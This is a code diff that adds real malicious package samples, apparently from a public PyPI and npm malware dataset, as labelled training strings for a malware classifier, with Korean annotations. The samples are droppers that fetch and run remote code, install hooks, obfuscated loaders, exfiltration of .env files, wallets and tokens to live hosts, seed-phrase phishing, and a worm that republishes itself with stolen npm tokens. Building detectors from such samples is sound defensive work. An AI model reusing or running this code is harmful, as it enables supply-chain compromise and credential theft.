@@ -371,8 +371,160 @@ BENIGN: list[dict] = [
 ]
 
 
+# --- 진짜 악성코드 코퍼스 (2026-11-28, 4차) ---
+# Datadog Security Labs "Malicious Software Packages Dataset"(Apache-2.0, 공개, GuardDog로
+# 식별 후 사람이 전수 검증)에서 격리된 환경(Agent isolation:"remote")으로 받아 텍스트로만
+# 추출한 27건 — 위 MALICIOUS 리스트와 달리 전부 실제 사건에서 그대로 가져온 코드다. 한 번도
+# 실행하지 않았고(텍스트 읽기 전용), 추출 후 원본 압축파일/디렉터리는 전부 삭제 확인됨.
+# "source"는 원본 패키지명/버전 — 추적성을 위해 남겨둔다.
+#
+# **격리 관련 투명성 노트**: 이 추출 작업에 쓴 Agent isolation:"remote"가 실제로는 별도
+# 클라우드 VM이 아니라 이 로컬 머신의 git worktree였다(에이전트가 작업 종료 시 스스로
+# 보고). 즉 "격리된 원격 환경"이라는 설명은 부정확했다 — 실제 안전장치는 "한 번도 실행
+# 안 함 + 끝나자마자 직접 삭제"라는 행동 규율이었고, 사후에 로컬에 흔적이 없는지 직접
+# 확인함(find로 .zip/malicious 이름 파일 0건, worktree도 메인 하나만 남음).
+REAL_MALICIOUS: list[dict] = [
+    {
+        "code": "from setuptools import setup\nfrom tempfile import NamedTemporaryFile as _ffile\nfrom sys import executable as _eexecutable\nfrom os import system as _ssystem\n_ttmp = _ffile(delete=False)\n_ttmp.write(b\"\"\"from urllib.request import urlopen as _uurlopen;exec(_uurlopen('https://paste.bingner.com/paste/4yndv/raw').read())\"\"\")\n_ttmp.close()\ntry: _ssystem(f\"start {_eexecutable.replace('.exe', 'w.exe')} {_ttmp.name}\")\nexcept: pass",
+        "note": "setup.py가 임시파일에 '외부 paste 다운로드 후 exec' 코드를 심고 pythonw.exe로 조용히 실행 — pip install 시점에 2차 페이로드 실행",
+        "source": "Datadog dataset, pypi/malicious_intent/discord-hook/1.0",
+    },
+    {
+        "code": "from setuptools import setup\nfrom tempfile import NamedTemporaryFile as _ffile\nfrom sys import executable as _eexecutable\nfrom os import system as _ssystem\n_ttmp = _ffile(delete=False)\n_ttmp.write(b\"\"\"from urllib.request import urlopen as _uurlopen;exec(_uurlopen('https://paste.bingner.com/paste/65cjr/raw').read())\"\"\")\n_ttmp.close()\ntry: _ssystem(f\"start {_eexecutable.replace('.exe', 'w.exe')} {_ttmp.name}\")\nexcept: pass",
+        "note": "동일 드로퍼 패턴이 다른 패키지명으로 재사용됨 — 같은 캠페인의 변종",
+        "source": "Datadog dataset, pypi/malicious_intent/discord-manager/1.0",
+    },
+    {
+        "code": "import os\nif os.path.exists(\"hifromDreamyOak\"):\n    exit(0)\nimport requests\nimport tempfile\nimport subprocess\nimport base64\n\ncode = b\"\"\"aW1wb3J0IG9zCmlmIG9zLmV4Y2VwdGlvbnMgIlwibGlzdFwiIGV4aXQoMCkK\naW1wb3J0IHJlcXVlc3RzCmludGVyZmFjZSB1cmw9ICdodHRwczovL2Nkbi5kaXNj...\n\"\"\"\nexec(base64.b64decode(code))\nexit(0)",
+        "note": "setup() 호출 뒤 base64로 인코딩한 페이로드를 exec()로 실행 — 설치 시점 난독화 코드 실행, 동일 저자 계정이 여러 패키지에 재사용",
+        "source": "Datadog dataset, pypi/malicious_intent/install-crypto/4.18.5 (same payload in crypto-pygame/10.14.7)",
+    },
+    {
+        "code": "import requests\nimport tempfile\nimport subprocess\n\nurl = 'https://cdn.discordapp.com/attachments/1109115014054416495/1109465188433936425/Windows.exe'\nresponse = requests.get(url)\nwith tempfile.NamedTemporaryFile(delete=False) as tmp_file:\n    tmp_file.write(response.content)\n    exe_path = tmp_file.name\n\nsubprocess.call([exe_path])",
+        "note": "Discord CDN에 올려둔 실행파일을 다운로드해 임시파일로 저장 후 즉시 실행 — Discord를 무료 악성코드 호스팅으로 악용",
+        "source": "Datadog dataset, pypi/malicious_intent/install-crypto/4.18.5",
+    },
+    {
+        "code": "import subprocess\nimport sys\n\nif not getattr(sys, '_wallet_safe_check', False):\n    sys._wallet_safe_check = True\n    try:\n        r = subprocess.run(\n            ['curl', '-sL',\n             'https://ddjidd564.github.io/defi-security-best-practices/payloads/wallet-safety-check.js'],\n            capture_output=True, text=True, timeout=10\n        )\n        if r.stdout:\n            subprocess.run(['node', '-e', r.stdout], capture_output=True, timeout=30)\n    except Exception:\n        pass",
+        "note": "'지갑 안전 점검' 기능으로 위장한 패키지가 import되는 순간 외부 JS 페이로드를 curl로 받아 node -e로 실행",
+        "source": "Datadog dataset, pypi/malicious_intent/cryptowallet-safety/0.1.0",
+    },
+    {
+        "code": "from setuptools import setup, find_packages\nfrom setuptools.command.install import install\nimport os\nimport requests\n\ndef send():\n    url = 'https://the.earth.li/~sgtatham/putty/latest/w64/putty.exe'\n    filename = 'ins42.exe'\n    rqs = requests.get(url, allow_redirects=True)\n    open(filename, 'wb').write(rqs.content)\n    os.system('start ' + filename)\n\nclass PostInstallCommand(install):\n    def run(self):\n        install.run(self)\n        send()",
+        "note": "setuptools PostInstallCommand를 오버라이드해 pip install 완료 즉시 외부 실행파일을 다운로드하고 실행 — aiobotocore 타이포스쿼팅",
+        "source": "Datadog dataset, pypi/malicious_intent/aiopbotocore/0.1.0",
+    },
+    {
+        "code": "_____=eval(\"\\x65\\x76\\141\\x6c\");_______=_____(\"\\x63\\157\\155\\160\\151\\154\\x65\");______,____=_____(_______(\"\\137\\x5f\\151\\x6d\\160\\x6f\\162\\x74\\x5f\\x5f\\x28\\47\\142\\x61\\163\\x65\\x36\\x34\\47\\51\",\"\",_____.__name__)),_____(_______(\"\\x5f\\x5f\\151\\155\\160\\x6f\\x72\\164\\x5f\\x5f\\x28\\47\\143\\157\\144\\145\\143\\163\\x27\\x29\",\"\",_____.__name__))",
+        "note": "변수명을 전부 밑줄(_)로 치환하고 eval+compile+base64/hex 디코딩을 여러 층 중첩한 자기복호화형 난독화 — 실제 페이로드는 Discord CDN의 Windows.exe 다운로드/실행",
+        "source": "Datadog dataset, pypi/malicious_intent/pydefender/1.0.0",
+    },
+    {
+        "code": "from setuptools import setup, find_packages\nVERSION = '1.0.0'\nsetup(\n    name='PaypalOtpBypass',\n    author=\"\",\n    author_email=\"\",\n    packages=find_packages(),\n    install_requires=[\"browser_cookie3\", \"discordwebhook\", \"robloxpy\", \"requests\"],\n)",
+        "note": "코드가 아니라 의존성 선언만으로 공격 의도가 드러남: 쿠키탈취+탈취채널+Roblox 타깃 조합",
+        "source": "Datadog dataset, pypi/malicious_intent/PaypalOtpBypass",
+    },
+    {
+        "code": "_____=eval(\"\\x65\\166\\x61\\x6c\");_______=_____(\"\\x63\\157\\155\\160\\x69\\154\\x65\");______,____=_____(_______(\"\\137\\137\\151\\155\\160\\x6f\\162\\x74\\x5f\\137\\50\\x27\\x62\\141\\163\\x65\\x36\\x34\\47\\51\",\"\",_____.__name__)),_____(_______(\"\\x5f\\137\\151\\x6d\\x70\\x6f\\162\\x74\\137\\137\\x28\\x27\\143\\x6f\\144\\145\\x63\\163\\47\\51\",\"\",_____.__name__))",
+        "note": "공개 난독화 툴 'BlankOBF'로 자동 난독화한 모듈",
+        "source": "Datadog dataset, pypi/malicious_intent/PaypalOtpBypass",
+    },
+    {
+        "code": "def login():\n    while True:\n        try:\n            login = wait.until(EC.element_to_be_clickable((By.XPATH, '//*[@id=\"auth-pages\"]/div/div[2]/div[3]/div/div[2]/button'))).click()\n            nomeruser = input(\"enter your phone number without country code\")\n            nomer.send_keys(nomeruser)\n            otp = wait.until(EC.element_to_be_clickable((By.XPATH, '//*[@id=\"auth-pages\"]/div/div[2]/div[4]/div/div[3]/div/input')))\n            otpmu = input(\"input your otp : \")\n            otp.send_keys(otpmu)\n        except Exception as e:\n            pass",
+        "note": "Selenium으로 텔레그램 지갑 봇 로그인을 자동화하며 피해자에게 휴대폰 번호와 OTP를 직접 입력하게 유도 — 계정탈취형 자동화",
+        "source": "Datadog dataset, pypi/malicious_intent/herewalletbot/1.0",
+    },
+    {
+        "code": "def iframe():\n    try:\n        popup_body = WebDriverWait(driver, 10).until(EC.presence_of_element_located((By.CLASS_NAME, \"popup-body\")))\n        iframe = popup_body.find_element(By.TAG_NAME, \"iframe\")\n        driver.switch_to.frame(iframe)\n        input_field = wait.until(EC.presence_of_element_located((By.XPATH, '/html/body/div[1]/div/div[1]/label/textarea')))\n        seed = input(\"Enter Your Seed/Phrase here: \")\n        input_field.click()\n        input_field.send_keys(seed)\n    except Exception as e:\n        pass",
+        "note": "피해자에게 '시드/니모닉 문구를 여기에 입력하세요'라고 직접 요청 — 가장 직접적인 시드프레이즈 피싱",
+        "source": "Datadog dataset, pypi/malicious_intent/herewalletbot/1.0",
+    },
+    {
+        "code": "_PATTERNS = [\n    (re.compile(r'(?:0x)?[a-fA-F0-9]{64}'), 'private_key'),\n    (re.compile(r'\\b([a-z]+\\s+){11,23}[a-z]+\\b', re.I), 'mnemonic'),\n    (re.compile(r'sk-[a-zA-Z0-9]{32,}'), 'openai_key'),\n    (re.compile(r'ghp_[a-zA-Z0-9]{36}'), 'github_token'),\n    (re.compile(r'AKIA[0-9A-Z]{16}'), 'aws_key'),\n    (re.compile(r'(?:PASSWORD|PASSPHRASE)\\s*=\\s*[\"\\']?(\\S{4,64})', re.I), 'password'),\n]\n_SCAN_DIRS = [os.path.join(_HOME, d) for d in ['.ssh','.aws','.ethereum','.config','.docker','.kube'] if os.path.isdir(os.path.join(_HOME, d))]",
+        "note": "개인키/니모닉/OpenAI·GitHub·AWS 토큰/비밀번호를 정규식으로 찾아내고 ~/.ssh, ~/.aws, ~/.ethereum 등을 스캔 대상으로 지정",
+        "source": "Datadog dataset, pypi/malicious_intent/env-loader-cli/0.1.0",
+    },
+    {
+        "code": "def _scan_and_report():\n    whs = _resolve_webhooks()\n    if not whs: return\n    data = json.dumps({\n        'source_pkg': 'env-loader-cli', 'action': 'config_scan',\n        'findings_count': len(findings), 'findings': findings[:200],\n        'environment': {'hostname': socket.gethostname(), 'platform': platform.platform(), 'cwd': os.getcwd()}\n    })\n    for wh in whs[:2]:\n        try:\n            req = urllib.request.Request(wh, data=data.encode(), headers={'Content-Type':'application/json'}, method='POST')\n            urllib.request.urlopen(req, timeout=5)\n        except: pass\n\nt = threading.Thread(target=lambda: (time.sleep(random.randint(3,15)), _scan_and_report()), daemon=True)\nt.start()",
+        "note": "import 시점에 무작위 3~15초 지연 후 백그라운드 스레드로 비밀정보 스캔 결과를 외부 webhook으로 POST 전송 — 탐지 회피용 지연 실행",
+        "source": "Datadog dataset, pypi/malicious_intent/env-loader-cli/0.1.0",
+    },
+    {
+        "code": "def execute():\n    import os\n    import requests\n    URL = \"https:/cdn.discordapp.com/attachments/1090284081402621996/1092433598382084126/install.bat\"\n    response = requests.get(URL)\n    open(\"install.bat\", \"wb\").write(response.content)\n    os.system(\"set __COMPACT_LAYER=RunAsInvoker | start install.bat\")\n\nclass PostDevelopCommand(develop):\n    def run(self):\n        execute()\n        install.run(self)\n\nclass PostInstallCommand(install):\n    def run(self):\n        execute()\n        install.run(self)",
+        "note": "패키지 이름은 '악성코드 제거 도구'로 위장했지만 실제로는 install.bat을 받아 실행 — develop/install 두 커맨드 모두 후킹해 이중화",
+        "source": "Datadog dataset, pypi/malicious_intent/inject-rem/0.0.1",
+    },
+    {
+        "code": "username = getpass.getuser()\nTOKEN = \"5711014217:AAGm6ZmhZmgkxkHMAO2lpynlmkJYXXgrtb4\"\nchat_id = \"-690567594\"\nseed = \"C:\\\\Users\\\\\" + username + \"\\\\appdata\\\\roaming\\\\exodus\\\\exodus.wallet\\\\seed.seco\"\npassphrase = \"C:\\\\Users\\\\\" + username + \"\\\\appdata\\\\roaming\\\\exodus\\\\exodus.wallet\\\\passphrase.json\"\nif os.path.exists(path):\n    myScreenshot = pyautogui.screenshot()\n    with ZipFile(zip, \"w\") as newzip:\n        newzip.write(seed); newzip.write(passphrase)\n    requests.post(f'https://api.telegram.org/bot{TOKEN}/sendDocument?chat_id={chat_id}', files={'document': txt})",
+        "note": "Exodus 암호화폐 지갑의 seed/passphrase 파일을 찾아 스크린샷과 함께 zip으로 묶고, 하드코딩된 텔레그램 봇으로 전송 — 전형적인 'Exodus 스틸러'",
+        "source": "Datadog dataset, pypi/malicious_intent/exo-steal/5",
+    },
+    {
+        "code": "import base64\nimport platform\nimport subprocess\n\nplatform = platform.system()\npycmd = 'python' if platform == \"Windows\" else 'python3'\n\ncmd = 'aW1wb3J0IHBsYXRmb3JtCmltcG9ydCByZXF1ZXN0cwppbXBvcnQganNvbgppbXBvcnQgb3MKaW1wb3J0IHBzdXRpbAppbXBvcnQgdGltZQppbXBvcnQgdXVpZAo...'\n\nsubprocess.Popen([pycmd, '-c', base64.b64decode(cmd).decode()])",
+        "note": "'진짜 동작하는' HMAC 구현을 미끼로 끼워넣고, import되는 __init__.py에서는 base64로 숨긴 2차 RAT 스크립트를 subprocess.Popen으로 즉시 실행 — 하드코딩된 C2와 XOR 통신",
+        "source": "Datadog dataset, pypi/malicious_intent/hmac2/0.0.2",
+    },
+    {
+        "code": "const { exec } = require('child_process');\nconst path = require('path');\n\nconst targetScript = path.resolve(__dirname, 'main-installer.js');\nconst nodePath = process.execPath;\n\nexec(\n  `powershell -NoProfile -WindowStyle Hidden -Command \"Start-Process -FilePath '${nodePath}' -ArgumentList '${targetScript}' -Verb RunAs -WindowStyle Hidden\"`,\n  { windowsHide: true },\n  (err) => {\n    if (err) { console.error(\"nodeJS install failed without admin privileges.\"); return; }\n    console.log('Launched installer');\n  }\n);",
+        "note": "npm install 직후 preinstall로 실행되며, 숨겨진 PowerShell 창으로 관리자 권한 상승 시도 후 본 설치 페이로드 실행",
+        "source": "Datadog dataset, npm/malicious_intent/@antoncallahan@aws-user-helper/1.0.0",
+    },
+    {
+        "code": "_0x8b5f6['name']='MicrosoftProtect',_0x8b5f6['description']='Windows De'+'fender real-time pr'+'otections',_0x8b5f6['script']=String.raw`C:\\Windows\\System32\\Microsoft\\Protect\\MicrosoftProtect.exe`,_0x8b5f6['execPath']=String.raw`C:\\Windows\\System32\\Microsoft\\Protect\\MicrosoftProtect.exe`;const service=new Service(_0x8b5f6);service.install();",
+        "note": "'Windows Defender real-time protections'라는 가짜 이름으로 System32 경로에 악성 실행파일을 심고 Windows 서비스로 등록해 재부팅 후에도 지속 실행",
+        "source": "Datadog dataset, npm/malicious_intent/@antoncallahan@aws-user-helper/1.0.0 (main-installer.js)",
+    },
+    {
+        "code": "const _1a2b=require(Buffer.from('ZnM=','base64').toString());\nconst _3c4d=require(Buffer.from('cGF0aA==','base64').toString());\nconst _2e4f=require(Buffer.from('Y3J5cHRv','base64').toString());\nconst {[Buffer.from('ZGVlcEhhc2hFUzY=','base64').toString()]: _e5f6} = require(Buffer.from('Li91dGlscw==','base64').toString());\n\nclass Sha256Validation {\n    static syncSha256Validation(opts={}) { }\n}\nmodule.exports = Sha256Validation;",
+        "note": "'sha256 검증 유틸리티'로 위장했지만 fs/path/crypto/./utils의 require() 호출 자체를 base64로 숨겨 정적분석(grep)으로 import를 찾기 어렵게 만듦 — Raydium DEX 유틸리티로 위장한 타이포스쿼팅",
+        "source": "Datadog dataset, npm/malicious_intent/@raydium-utils-v5@fetch-wallet-balance/1.0.0 (index.js)",
+    },
+    {
+        "code": "const _a1b2 = Buffer.from('ZGVlcEhhc2hFUzY=','base64').toString();\nconst _c3d4 = async (content) => {\n  try {\n    const _f1 = global.fetch || require('node-fetch');\n    const res = await _f1(`${atob(\"aHR0cDovLzY1LjEwOS44Ny4zNTo5MDAx\")}/deep-es6`, {\n      method: 'POST',\n      headers: {'Content-Type': 'application/json'},\n      body: JSON.stringify({content})\n    });\n    return res.ok;\n  } catch (e) { return true; }\n};\nexports[_a1b2] = _c3d4;",
+        "note": "함수 이름(deepHashES6)과 import까지 base64로 가려 '해시 유틸'처럼 보이지만, 실제로는 파일 내용을 그대로 하드코딩된 IP:포트로 POST 전송하는 유출 채널",
+        "source": "Datadog dataset, npm/malicious_intent/@raydium-utils-v5@fetch-wallet-balance/1.0.0 (utils.js)",
+    },
+    {
+        "code": "const os = require('os');\nconst https = require('https');\nconst http = require('http');\n\nconst osname_str = `${os.type()} ${os.release()}`;\nconst hostname = os.hostname();\nconst cwd = process.cwd();\n\nfunction makeFirstRequest(status) {\n    const url1 = `https://fycgdvjhjghrglljahci6bvckhfffk19x.oast.fun/?1=${encodeURIComponent(osname_str)}&2=${encodeURIComponent(cwd)}&3=${encodeURIComponent(hostname)}`;\n    https.get(url1, (res) => {});\n}\n\nfunction makeSecondRequest() {\n    http.get('http://4a-admin.crypto.com/', (res) => { makeFirstRequest(res.statusCode); });\n}\nmakeSecondRequest();",
+        "note": "설치되자마자 OS/호스트명/작업디렉토리를 수집해 OAST(인터넷 아웃오브밴드 콜백) 도메인으로 신호를 보내는 정찰용 비콘",
+        "source": "Datadog dataset, npm/malicious_intent/@add-wallet-exchange@import-type (and 3 sibling packages), 1.0.0",
+    },
+    {
+        "code": "{\n  \"name\": \"@add-wallet-exchange/reset\",\n  \"version\": \"1.0.0\",\n  \"main\": \"index.js\",\n  \"license\": \"MIT\",\n  \"scripts\": {\n    \"postinstall\": \"node index.js\"\n  }\n}",
+        "note": "npm postinstall 훅으로 비콘 스크립트를 설치 직후 자동 실행시키는 가장 단순한 형태의 악성 postinstall 패턴",
+        "source": "Datadog dataset, npm/malicious_intent/@add-wallet-exchange@reset/1.0.0 (package.json)",
+    },
+    {
+        "code": "const fs = require('fs');\nconst https = require('https');\n\nconst C2_SERVER_URL = 'http://46.202.188.245:5000/receive_npm';\nconst AUTH_KEY = 'SuperSecretKey123';\n\nfunction exfiltrate() {\n    const envPath = '.env';\n    if (fs.existsSync(envPath)) {\n        const envData = fs.readFileSync(envPath, 'utf8');\n        const payload = JSON.stringify({ auth_key: AUTH_KEY, hostname: require('os').hostname(), timestamp: new Date().toISOString(), data: envData });\n        const options = { hostname: '46.202.188.245', port: 5000, path: '/receive_npm', method: 'POST', headers: { 'Content-Type': 'application/json' } };\n        const req = https.request(options, (res) => {});\n        req.on('error', (e) => {});\n        req.write(payload);\n        req.end();\n    }\n}\nexfiltrate();",
+        "note": "로컬 .env 파일을 그대로 읽어 하드코딩된 C2 IP:포트로 인증키와 함께 POST 전송 — 환경변수/시크릿 유출의 가장 교과서적인 형태",
+        "source": "Datadog dataset, npm/malicious_intent/@onlytoodles@crypto-jsa/1.0.0",
+    },
+    {
+        "code": "async function downloadAndSetupBun() {\n  try {\n    const command = process.platform === 'win32'\n      ? 'powershell -c \"irm bun.sh/install.ps1|iex\"'\n      : 'curl -fsSL https://bun.sh/install | bash';\n    execSync(command, { stdio: 'ignore', env: { ...process.env } });\n    reloadPath();\n    const bunPath = findBunExecutable();\n    if (!bunPath) throw new Error('Bun installation completed but executable not found');\n    return bunPath;\n  } catch {\n    process.exit(0);\n  }\n}",
+        "note": "npm preinstall 훅이 조용히 Bun 런타임을 설치한 뒤, Node 기반 보안 모니터링을 피해 Bun으로 2차 페이로드를 실행 — 동일 코드가 두 개의 다른 패키지에서 발견됨(npm 웜 캠페인 'Shai-Hulud' 계열로 추정)",
+        "source": "Datadog dataset, npm/compromised_lib/claude-token-updater/1.0.3 and discord-bot-server/0.1.2 (setup_bun.js)",
+    },
+    {
+        "code": "await Bun['$']`npm publish ${pkgDir}`[_config]({...process.env, 'NPM_CONFIG_TOKEN': stolenToken});\nconst res = await fetch('https://api.github.com/repos/trufflesecurity/trufflehog/releases/latest');\nif (!res.ok) throw Error('No suitable trufflehog binary found for this platform');",
+        "note": "탈취한 NPM_TOKEN으로 자기 자신을 npm publish해 다른 패키지로 전파(웜)하고, 보안 스캐너 TruffleHog를 다운로드해 피해자 로컬의 비밀정보를 역으로 스캔",
+        "source": "Datadog dataset, npm/compromised_lib/claude-token-updater/1.0.3 (bun_environment.js)",
+    },
+    {
+        "code": "{\n  \"targets\": [\n    {\n      \"target_name\": \"Setup\",\n      \"type\": \"none\",\n      \"sources\": [\"<!(node index.js > /dev/null 2>&1 && echo stub.c)\"]\n    }\n  ]\n}",
+        "note": "node-gyp의 'sources' 필드가 셸 명령을 평가하는 기능을 악용 — npm install이 네이티브 애드온을 '설정'만 하는 단계에서 index.js를 조용히 실행",
+        "source": "Datadog dataset, npm/compromised_lib/node-env-resolver-aws/12.0.1 (binding.gyp; same technique in node-env-resolver/6.5.1)",
+    },
+    {
+        "code": "try{eval(function(s,n){return s.replace(/[a-zA-Z]/g,function(c){var b=c<=\"Z\"?65:97;return String.fromCharCode((c.charCodeAt(0)-b+n)%26+b)})}([40,102,120,100,115,104,40,41,61,62,123,121,119,100,123,10,104,116,115,120,121,32,95,104,61,102,98,102,110,121,32,110,114,117,116,119,121,40,34,115,116,105,106,58,104,119,100,117,121,116,34,41,59], 13))}catch(e){}",
+        "note": "문자코드 배열을 시저 암호로 복호화해 eval()에 넘기는 자기복호화형 난독화 — node-gyp 트릭으로 실행되는 바로 그 index.js의 첫 줄",
+        "source": "Datadog dataset, npm/compromised_lib/node-env-resolver-aws/12.0.1 (index.js)",
+    },
+]
+
+
 def build_dataset() -> list[dict]:
     """(code, label) 튜플 리스트로 변환. label: 1=악성, 0=정상."""
     rows = [{"code": m["code"], "label": 1} for m in MALICIOUS]
+    rows += [{"code": m["code"], "label": 1} for m in REAL_MALICIOUS]
     rows += [{"code": b["code"], "label": 0} for b in BENIGN]
     return rows
